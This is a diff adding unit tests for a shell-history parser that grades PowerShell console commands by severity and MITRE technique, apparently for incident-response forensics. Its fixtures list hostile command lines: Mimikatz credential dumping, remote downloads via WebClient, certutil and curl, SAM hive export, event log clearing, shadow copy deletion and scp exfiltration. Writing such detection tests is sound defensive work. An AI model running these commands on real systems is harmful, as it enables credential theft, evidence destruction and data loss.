@@ -183,6 +183,54 @@ describe("parseShellHistoryFile — classification + IOCs", () => {
   });
 });
 
+// #4220: in a PowerShell console history a command gets the grade it gets in a transcript.
+describe("parseShellHistoryFile — PowerShell console history", () => {
+  const grade = (line: string, powershell?: boolean) => {
+    const e = parseShellHistoryFile(line, { powershell }).events[0];
+    return { severity: e.severity, mitre: e.mitreTechniques ?? [] };
+  };
+
+  it.each([
+    ["Invoke-Mimikatz -DumpCreds", "High"],
+    ["(New-Object Net.WebClient).DownloadFile('http://203.0.113.5/a.bin','C:\\Temp\\a.bin')", "Medium"],
+    ["certutil -urlcache -split -f http://203.0.113.5/a.bin a.bin", "Medium"],
+    ["net user helper1 Example-Word-1 /add", "Medium"],
+  ])("grades %s %s", (line, severity) => {
+    expect(grade(line, true).severity).toBe(severity);
+    expect(grade(line, true).mitre).toContain("T1059.001");
+  });
+
+  it("keeps the text of the row", () => {
+    const [e] = parseShellHistoryFile("Invoke-Mimikatz", { powershell: true, user: "jdoe" }).events;
+    expect(e.description).toBe("Shell command [jdoe]: Invoke-Mimikatz");
+  });
+
+  it("never lowers a grade or drops a label the shell rules gave", () => {
+    for (const line of [
+      "wevtutil cl Security",
+      "vssadmin delete shadows /all",
+      "reg save HKLM\\SAM C:\\Temp\\s.hiv",
+      "scp C:\\Temp\\a.zip helper1@192.0.2.10:/srv/in",
+      "curl http://203.0.113.5/a.bin -o a.bin",
+    ]) {
+      const before = grade(line);
+      const after = grade(line, true);
+      expect(after.severity, line).toBe(before.severity);
+      expect(after.mitre, line).toEqual(expect.arrayContaining(before.mitre));
+      if (!line.startsWith("reg")) expect(after.mitre, line).not.toContain("T1003");
+    }
+  });
+
+  it("leaves ordinary Linux lines at Info in any other shell history", () => {
+    for (const line of [
+      "iex -S mix",
+      "docker run -e /usr/local/share/app/config/settings img",
+      "cd /srv/app/add",
+    ])
+      expect(grade(line).severity, line).toBe("Info");
+  });
+});
+
 describe("userFromHistoryFilename", () => {
   it("strips the import sequence prefix and history suffix", () => {
     expect(userFromHistoryFilename("0001_nina.kapoor.bash_history")).toBe("nina.kapoor");
